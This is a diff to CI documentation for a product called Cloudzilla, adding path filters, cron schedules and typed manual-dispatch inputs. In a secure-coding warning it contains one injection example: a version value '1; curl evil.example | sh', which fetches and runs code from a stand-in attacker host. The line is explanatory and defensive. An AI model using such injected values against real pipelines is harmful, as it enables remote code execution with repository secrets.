@@ -13,6 +13,7 @@ A **Run** is one execution of one Workflow for one commit, numbered per Reposito
   new tip a pull request merge leaves on its base branch;
 - a pull request that is opened, reopened or has new commits (`opened`, `reopened`, `synchronize`), run for the head
   commit;
+- a time in a Workflow's `on.schedule`, on the default branch ([Schedule](#schedule));
 - **Run workflow** on the Actions tab, or `POST /api/repos/{owner}/{repo}/actions/dispatch`, for a Workflow with
   `workflow_dispatch`.
 
@@ -70,28 +71,150 @@ is cancelled as "no runner".
 
 ## Supported keys
 
-| Level                                | Keys                                                                                                                     |
-| ------------------------------------ | ------------------------------------------------------------------------------------------------------------------------ |
-| Workflow                             | `name`, `on`, `env`, `concurrency` (`group`, `cancel-in-progress`), `jobs`                                               |
-| `on`                                 | `push` (`branches`, `tags`), `pull_request` (`types`: `opened`, `reopened`, `synchronize`), `workflow_dispatch`          |
-| Job                                  | `name`, `runs-on`, `needs`, `if`, `env`, `container` (image string), `timeout-minutes`, `strategy`, `steps`, `artifacts` |
-| `strategy`                           | `matrix` (axes, `include`, `exclude`), `fail-fast`                                                                       |
-| Step                                 | `name`, `run`, `env`, `if`, `timeout-minutes`, `working-directory`, `shell` (`sh` or `bash`)                             |
-| `artifacts` (a Cloudzilla extension) | a list of `{name, path}` on the Job                                                                                      |
+| Level                                | Keys                                                                                                                                                                                              |
+| ------------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Workflow                             | `name`, `on`, `env`, `concurrency` (`group`, `cancel-in-progress`), `jobs`                                                                                                                        |
+| `on`                                 | `push` (`branches`, `tags`, `paths`, `paths-ignore`), `pull_request` (`types`: `opened`, `reopened`, `synchronize`; `paths`, `paths-ignore`), `schedule` (`cron`), `workflow_dispatch` (`inputs`) |
+| Job                                  | `name`, `runs-on`, `needs`, `if`, `env`, `container` (image string), `timeout-minutes`, `strategy`, `steps`, `artifacts`                                                                          |
+| `strategy`                           | `matrix` (axes, `include`, `exclude`), `fail-fast`                                                                                                                                                |
+| Step                                 | `name`, `run`, `env`, `if`, `timeout-minutes`, `working-directory`, `shell` (`sh` or `bash`)                                                                                                      |
+| `artifacts` (a Cloudzilla extension) | a list of `{name, path}` on the Job                                                                                                                                                               |
 
-`on: push` alone, or a list of events, is accepted. `pull_request` defaults to all three types. `workflow_dispatch`
-takes a ref and no inputs. `timeout-minutes` defaults to 60 and may not pass 360.
+`on: push` alone, or a list of events, is accepted. `pull_request` defaults to all three types. `timeout-minutes`
+defaults to 60 and may not pass 360.
 
 `branches` and `tags` take glob patterns: `*` matches within one path segment, `**` crosses `/`, `?` and `+` apply to
-the previous character, and a leading `!` removes earlier matches. A list needs one pattern without `!`. With neither
-key, every branch and tag matches; with only one, the other kind of ref does not.
+the previous character, and a leading `!` removes earlier matches. A list needs one pattern without `!`. A list of
+patterns, or of a `choice` input's options, may hold up to 64 KiB. With neither key, every branch and tag matches; with
+only one, the other kind of ref does not.
+
+### Path filters
+
+`paths` on `push` or `pull_request` starts the Workflow only when a changed file matches; `paths-ignore` starts it
+unless every changed file matches. An event takes one of the two, not both: use `!` patterns in `paths` to include and
+exclude. They take the same patterns as `branches`, and a `**/` also matches no directory at all, so `**/*.md` covers
+`README.md`. A moved file counts under its old and its new path. A pattern is written from the repository root and
+matches whole paths: a leading or trailing `/`, a `.` or `..` segment, and `[`, `]` or `\` fail the parse, because a
+filter that never matches would pass every required check. Write `api/**` for a directory and `*` for a name with
+brackets.
+
+```yaml
+on:
+  pull_request:
+    paths: ["api/**", "!api/docs/**"]
+```
+
+What counts as changed:
+
+| Event                  | Compared                                                                        |
+| ---------------------- | ------------------------------------------------------------------------------- |
+| Push to a branch       | The old tip with the new tip, so a force-push works                             |
+| First push of a branch | The merge base with the default branch with the new tip                         |
+| Push of a tag          | Nothing: path filters are ignored                                               |
+| `pull_request`         | The merge base with the base branch with the head: every file the Files tab has |
+
+The filter matches, and the Workflow runs, when nothing is known to have changed: no merge base, an old tip that is
+gone, an empty diff, more than 3,000 changed files, or patterns and paths too long to match in a few seconds. It also
+matches on a fork pull request whose files under `.cloudzilla/workflows/` differ from the base branch's current ones, so
+neither an edited filter nor an outdated one lets a fork pass a required check without the approval its Run waits for.
+
+**Required checks.** A Workflow skipped by its path filter creates no Run and posts `success`, "Skipped: no matching
+paths", on each of its Jobs' `ci/<job id>` contexts, unless the commit already has a status there. GitHub posts nothing,
+which leaves a required check pending forever. A `push` filter sees only that push: a docs-only push after a broken one
+passes the check. Put the filter on `pull_request` when branch protection requires the check.
+
+### Schedule
+
+`schedule` takes up to 20 cron entries:
+
+```yaml
+on:
+  schedule:
+    - cron: "30 4 * * MON-FRI"
+    - cron: "0 0 1 * *"
+```
+
+The five fields are minute, hour, day of month, month and day of week, in UTC. Each takes `*`, a value, a range (`1-5`),
+a step (`*/15`, `1-30/5`, `20/15`) or a comma-separated list of those; months and weekdays also take names, and Sunday
+is 0 or 7. When both day fields are set, a day that matches either one counts; a field that starts with `*` is not set.
+There are no `@daily` macros, and a day that never comes (30 February) fails the parse.
+
+Only the default branch's Workflow files count, at its tip when the time comes. `workflow_schedules` caches them:
+`SyncSchedules` rebuilds a repository's rows after a push, merge or pull mirror sync that moves the default branch, and
+after the default branch changes. A file that does not parse has no schedule until it is fixed. An imported or forked
+repository, or one whose file had `schedule` before the instance supported it, has none until its default branch next
+moves.
+
+`RunSchedules` polls every 30 seconds, so a Run starts up to half a minute late. A claim is a two-minute lease on the
+row, taken with `SKIP LOCKED`, so several instances start one Run per tick, and a tick whose instance dies is taken up
+by another. A Run that fails to start is tried again every two minutes until it is an hour late. After downtime a missed
+time runs once, however many were missed. Scheduled Runs of one Workflow start at least 5 minutes apart: a time that
+comes sooner is skipped.
+
+A scheduled Run has no user. `github.actor` is the owner, `github.event_name` is `schedule`, and a failure notifies only
+users who watch the repository's failed Runs. It replaces an older scheduled Run of the same Workflow that is still
+queued. Scheduled and push Runs never replace each other, unless they share a `concurrency` group with
+`cancel-in-progress`. While CI is off for the repository, or the repository is archived, times pass without a Run and
+the next one after it is back on runs. The same goes for a [pull mirror](./repo-mirrors.md), whose upstream could
+otherwise run code here with the repository's secrets: its schedules start once mirroring stops. Cloudzilla never
+switches a schedule off for inactivity.
+
+### Inputs
+
+`workflow_dispatch` can declare up to 25 typed inputs:
+
+```yaml
+on:
+  workflow_dispatch:
+    inputs:
+      version:
+        description: Version to release
+        required: true
+      target:
+        type: choice
+        options: [staging, production]
+        default: staging
+      dry_run:
+        type: boolean
+        default: true
+```
+
+`type` is `string` (the default), `boolean`, `choice` or `number`; `environment` fails the parse. A name is letters,
+digits, `-` and `_`, starting with a letter or `_`. A `choice` needs `options`, and a `default` must be a valid value of
+its type.
+
+The values are checked against the Workflow file at the chosen ref before a Run exists. An unknown name, a required
+input with no value, a choice outside its options or a number that does not parse is refused with a message per input.
+An input that is not sent takes its default; one sent empty has no value. The Run keeps the resolved values, so a re-run
+uses them again.
+
+**Run workflow** draws a control per input of the chosen Workflow at the chosen ref, and shows a refused form again with
+each message under its field. The Run page lists the values to everyone who can read the repository, so never pass a
+secret as an input.
+
+Expressions read them as `inputs.<name>`, on the server and the runner. A `boolean` is a real boolean, so
+`if: inputs.dry_run` is false when it is unchecked, and a `number` is a number. In a Run started another way every input
+is empty, and an input without a value is an empty string, `false` for a boolean. `github.event.inputs` fails the parse.
+
+An input inlined into `run:` becomes part of the script, so whoever starts the Run can inject shell code. Pass it
+through `env:`:
+
+```yaml
+steps:
+  # Wrong: a version of `1; curl evil.example | sh` runs.
+  - run: ./release.sh ${{ inputs.version }}
+  # Right: the script sees a variable and its text never changes.
+  - run: ./release.sh "$VERSION"
+    env:
+      VERSION: ${{ inputs.version }}
+```
 
 ## Expressions
 
 `${{ }}` is accepted in string values and `if:` takes an expression with or without it.
 
 - Contexts: `github` (`sha`, `ref`, `ref_name`, `event_name`, `actor`, `repository`, `run_number`), `env`, `secrets`,
-  `matrix`, `needs.<id>.result`.
+  `matrix`, `needs.<id>.result`, `inputs`.
 - Functions: `success()`, `failure()`, `always()`, `cancelled()`, `contains`, `startsWith`, `endsWith`, `format`.
 - Operators: `==`, `!=`, `&&`, `||`, `!` and parentheses. String comparison ignores case.
 - An `if:` with no status function is treated as `success() && (…)`; with no `if:`, as `success()`.
@@ -109,7 +232,9 @@ the failed one.
 
 ## Limits
 
-50 Jobs per Run after matrix expansion and 200 Steps per Run; a matrix over the Job limit fails with the count.
+50 Jobs per Run after matrix expansion and 200 Steps per Run; a matrix over the Job limit fails with the count. A matrix
+may have up to 20 axes, and 1,000 `include` and `exclude` entries and their keys together, and a Workflow file up to 4
+MiB with its YAML aliases expanded.
 
 Logs and artifacts have their own limits, listed under [Logs and artifacts](#logs-and-artifacts).
 
@@ -117,8 +242,8 @@ Logs and artifacts have their own limits, listed under [Logs and artifacts](#log
 
 Each of these fails the parse with the file, line and key, as does any key not listed above:
 
-`uses` (actions and reusable workflows), `services`, `schedule`, `paths` filters, `pull_request_target`, `permissions`,
-`outputs`, `environment`, `defaults`, `workflow_call`, `workflow_dispatch` inputs.
+`uses` (actions and reusable workflows), `services`, `pull_request_target`, `permissions`, `outputs`, `environment`,
+`defaults`, `workflow_call`.
 
 `actions/upload-artifact` is a `uses:` step, so Cloudzilla has the job-level `artifacts:` list instead. An artifact
 `name` can use `${{ matrix.* }}`; the runner interpolates it before the upload.
